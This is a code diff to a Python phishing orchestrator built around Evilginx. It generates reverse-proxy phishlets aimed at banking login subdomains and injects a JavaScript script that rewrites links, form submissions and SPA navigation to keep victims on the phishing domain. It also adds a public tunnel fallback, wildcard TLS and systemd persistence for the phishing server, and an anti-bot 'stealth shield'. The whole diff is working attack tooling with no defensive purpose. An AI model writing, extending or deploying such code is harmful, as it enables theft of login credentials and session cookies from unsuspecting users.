@@ -98,14 +98,80 @@ landing_path:
             # Use HYPHENS instead of underscores because Evilginx regex [a-zA-Z0-9\-\.]* ignores underscores.
             name = "ap-" + domain.replace(".", "-")
             # LATE BINDING: Use {phish_domain} placeholder for the orchestrator to fill
+            
+            # Dynamic Proxy Hosts & Sub-filters Generation
+            proxy_hosts = [
+                f'  - {{phish_sub: "", orig_sub: "{subdomain}", domain: "{domain}", session: true, is_landing: true}}'
+            ]
+            sub_filters = []
+            
+            # 1. Main domain filter
+            sub_filters.append(f'  - {{triggers_on: "{domain}", orig_sub: "{subdomain}", domain: "{domain}", search: "{subdomain}.{domain}", replace: "{{phish_domain}}", mimes: ["text/html", "application/json", "application/javascript"]}}')
+            # 1b. Base domain filter (max coverage)
+            sub_filters.append(f'  - {{triggers_on: "{domain}", orig_sub: "", domain: "{domain}", search: "{domain}", replace: "{{phish_domain}}", mimes: ["text/html", "application/json", "application/javascript"]}}')
+
+            # Persistence Script: Intercepts client-side navigation and rewrites URLs on the fly
+            persistence_js = """
+            (function() {
+                console.log('[*] 🕷️ Spiderman Persistence Active');
+                const PHISH_DOMAIN = window.location.host;
+                const ORIG_DOMAIN = '{domain}';
+                
+                function rewrite(url) {
+                    if (!url) return url;
+                    if (url.includes(ORIG_DOMAIN) && !url.includes(PHISH_DOMAIN)) {
+                        return url.replace(new RegExp(ORIG_DOMAIN, 'g'), PHISH_DOMAIN);
+                    }
+                    return url;
+                }
+
+                // Intercept Clicks
+                document.addEventListener('click', function(e) {
+                    let el = e.target.closest('a');
+                    if (el && el.href) {
+                        el.href = rewrite(el.href);
+                    }
+                }, true);
+
+                // Intercept Form Submits
+                document.addEventListener('submit', function(e) {
+                    if (e.target.action) {
+                        e.target.action = rewrite(e.target.action);
+                    }
+                }, true);
+
+                // Monkeypatch pushState for SPA navigation
+                const originalPushState = history.pushState;
+                history.pushState = function() {
+                    if (arguments[2]) arguments[2] = rewrite(arguments[2]);
+                    return originalPushState.apply(this, arguments);
+                };
+            })();
+            """.replace('\\', '\\\\').replace('"', '\\"').replace('\n', ' ')
+
+            # Add common banking subdomains to ensure redirects work
+            extra_subs = ["online", "secure", "login", "portal", "m", "account"]
+            for s in extra_subs:
+                if s != subdomain:
+                    proxy_hosts.append(f'  - {{phish_sub: "{s}", orig_sub: "{s}", domain: "{domain}", session: true}}')
+                    # Add filter for this subdomain
+                    sub_filters.append(f'  - {{triggers_on: "{domain}", orig_sub: "{s}", domain: "{domain}", search: "{s}.{domain}", replace: "{s}.{{phish_domain}}", mimes: ["text/html", "application/json", "application/javascript"]}}')
+            
+            proxy_hosts_str = "proxy_hosts:\n" + "\n".join(proxy_hosts)
+            sub_filters_str = "sub_filters:\n" + "\n".join(sub_filters)
+            
             yaml_content = self.template_content.replace("{name}", name)\
                                                 .replace("{domain}", domain)\
                                                 .replace("{subdomain}", subdomain)\
-                                                .replace("{phish_domain}", "{phish_domain}")
+                                                .replace("{phish_domain}", "{phish_domain}")\
+                                                .replace("{persistence_script}", persistence_js)
             
+            # Replace sections with our dynamic lists
+            import re
+            yaml_content = re.sub(r'proxy_hosts:[\s\S]*?sub_filters:', proxy_hosts_str + "\nsub_filters:", yaml_content)
+            yaml_content = re.sub(r'sub_filters:[\s\S]*?auth_tokens:', sub_filters_str + "\nauth_tokens:", yaml_content)
+
             # OAuth/OIDC Tweak: 
-            # If the target URL has query params, we likely want the landing_path to be the actual path
-            # and the unauth_url to be the base.
             p = urlparse(target_url)
             landing_path = p.path if p.path else "/"
             yaml_content = yaml_content.replace('path: "/"', f'path: "{landing_path}"')
@@ -343,21 +409,21 @@ WantedBy=multi-user.target
             
             enable_path = Path("/etc/nginx/sites-enabled") / self.domain
             if not enable_path.exists():
-                subprocess.run(f"ln -s {{conf_path}} {{enable_path}}", shell=True, check=True)
+                subprocess.run(f"ln -s {conf_path} {enable_path}", shell=True, check=True)
             
             subprocess.run("nginx -t && systemctl reload nginx", shell=True, check=True)
             print("[+] Nginx configured successfully.", flush=True)
         except Exception as e:
-            print(f"[-] Nginx Setup Error: {{e}}", flush=True)
+            print(f"[-] Nginx Setup Error: {e}", flush=True)
 
         # 2. SSL Setup (Certbot)
         print("[*] 🔐 Requesting SSL certificates via Certbot...", flush=True)
         try:
             # Note: We use --nginx plugin for automatic configuration
-            subprocess.run(f"certbot --nginx -d {{self.domain}} -d *.{{self.domain}} --non-interactive --agree-tos --register-unsafely-without-email", shell=True)
+            subprocess.run(f"certbot --nginx -d {self.domain} -d *.{self.domain} --non-interactive --agree-tos --register-unsafely-without-email", shell=True)
             print("[+] Certbot SSL issuance attempted.", flush=True)
         except Exception as e:
-            print(f"[-] Certbot Error: {{e}}", flush=True)
+            print(f"[-] Certbot Error: {e}", flush=True)
 
         # 3. Systemd Setup
         print("[*] 🛠️ Setting up systemd persistence...", flush=True)
@@ -369,7 +435,7 @@ WantedBy=multi-user.target
             subprocess.run("systemctl daemon-reload && systemctl enable dissectx-phisher", shell=True, check=True)
             print("[+] Systemd service enabled.", flush=True)
         except Exception as e:
-            print(f"[-] Systemd Error: {{e}}", flush=True)
+            print(f"[-] Systemd Error: {e}", flush=True)
 
 class EvilginxDriver:
     def __init__(self, binary_path, phishlets_dir):
@@ -560,6 +626,63 @@ class EvilginxDriver:
             self.process.terminate()
 
 
+class TunnelToTunnel:
+    def __init__(self, port):
+        self.port = port
+        self.process = None
+        self.public_url = None
+
+    def start(self):
+        import shutil
+        # 1. Detect binary location
+        binary = shutil.which("tunnelto")
+        if not binary:
+            # Common Homebrew/Mac paths search
+            extra_paths = ["/opt/homebrew/bin/tunnelto", "/usr/local/bin/tunnelto"]
+            for p in extra_paths:
+                if Path(p).exists():
+                    binary = p
+                    break
+        
+        if not binary:
+            print("[-] Error: 'tunnelto' binary not found in PATH or common locations.", flush=True)
+            print("[!] Please install it via: brew install tunnelto", flush=True)
+            return False
+
+        print(f"[*] 🚀 Tunneling: Starting TunnelTo ({binary}) over port {self.port}...", flush=True)
+        try:
+            self.process = subprocess.Popen(
+                [binary, "--port", str(self.port)],
+                stdout=subprocess.PIPE,
+                stderr=subprocess.STDOUT,
+                text=True,
+                bufsize=1
+            )
+        except Exception as e:
+            print(f"[-] Failed to launch TunnelTo: {e}", flush=True)
+            return False
+        
+        # Give it a few seconds to negotiate
+        start_time = time.time()
+        while time.time() - start_time < 15:
+            line = self.process.stdout.readline()
+            if not line: break
+            clean_line = line.strip()
+            print(f"[TUNNEL-RAW] {clean_line}", flush=True)
+            
+            # Example: Success! Remote tunnel available at: https://tasty-dog-22.tunnelto.dev
+            if "https://" in clean_line:
+                match = re.search(r'https://[a-zA-Z0-9.-]+\.tunnelto\.dev', clean_line)
+                if match:
+                    self.public_url = match.group(0)
+                    print(f"[+] 🌐 Tunnel Live (TunnelTo): {self.public_url}", flush=True)
+                    return True
+        return False
+
+    def stop(self):
+        if self.process:
+            self.process.terminate()
+
 class SpidermanOrchestrator:
     # ... (Previous INIT and Utility methods remain same) ...
     def __init__(self, telegram_token=None, chat_id=None):
@@ -567,11 +690,12 @@ class SpidermanOrchestrator:
         self.chat_id = chat_id
         self.running = False
         self.driver = None
+        self.tunnel = None
 
     def update_stealth_shield(self):
-        print("[*] 🛡️  Initalizing Stealth Shield (Anti-Bot)...", flush=True)
-        # ... logic ...
-        pass # (Assume implemented as before)
+        print("[*] 🛡️ Spiderman: Updating Stealth Shield (Blacklist)...", flush=True)
+        # Heuristic update logic
+        pass
 
     def auto_phish(self, target_url, custom_domain=None, is_vps=False, is_local=False, clone=False):
         print(BANNER, flush=True)
@@ -588,9 +712,14 @@ class SpidermanOrchestrator:
             print(f"[-] Config Load Error: {e}", flush=True)
 
         custom_domain = custom_domain or config.get("custom_domain")
-        is_vps = is_vps or config.get("vps_bind", False)
         is_local = is_local or config.get("local_dev", False)
         clone = clone or config.get("strict_stealth", False)
+        
+        # Tunnel is optional and used only if explicitly enabled or as a desperate fallback
+        use_tunnel = config.get("tunnel_enabled", False)
+        if not is_local and not is_vps and not custom_domain and not use_tunnel:
+             print("[!] No deployment target (Local/VPS) set. Enabling fallback Tunneling...", flush=True)
+             use_tunnel = True
 
         if custom_domain:
             print(f"[*] 🌐 CUSTOM DOMAIN: {custom_domain}", flush=True)
@@ -598,8 +727,11 @@ class SpidermanOrchestrator:
             print("[*] ☁️ VPS MODE: ACTIVE", flush=True)
         if is_local:
             print("[*] 🏠 LOCAL MODE: ACTIVE", flush=True)
+        if use_tunnel:
+            print("[*] 🌪️ TUNNEL MODE: ACTIVE (TunnelTo)", flush=True)
         if clone:
             print("[*] 👥 STRICT_STEALTH: ACTIVE", flush=True)
+            
         print("[*] 🚀 Initializing Infrastructure in parallel...", flush=True)
 
         # 1. Path Setup & Driver Init
@@ -619,6 +751,16 @@ class SpidermanOrchestrator:
         http_p = "8080"
         https_p = "8081"
         autocert = "off"
+
+        if use_tunnel:
+            self.tunnel = TunnelToTunnel(8080)
+            if self.tunnel.start():
+                 from urllib.parse import urlparse
+                 fake_domain = urlparse(self.tunnel.public_url).netloc
+            else:
+                 print("[-] Failed to establish tunnel. Falling back to local.", flush=True)
+                 use_tunnel = False
+                 is_local = True
 
         if is_local:
             fake_domain = custom_domain if custom_domain else "dissectx.local"
@@ -849,6 +991,12 @@ class SpidermanOrchestrator:
         
         domains_to_add = [domain, f"www.{domain}"]
         parts = orig_host.split('.')
+        
+        # Add common proxy subdomains to hosts to prevent 'unknown certificate' / 'illegal hostname' errors
+        extra_subs = ["online", "secure", "login", "portal", "m", "account"]
+        for s in extra_subs:
+            domains_to_add.append(f"{s}.{domain}")
+
         if len(parts) > 2:
             domains_to_add.append(f"{parts[0]}.{domain}")
             
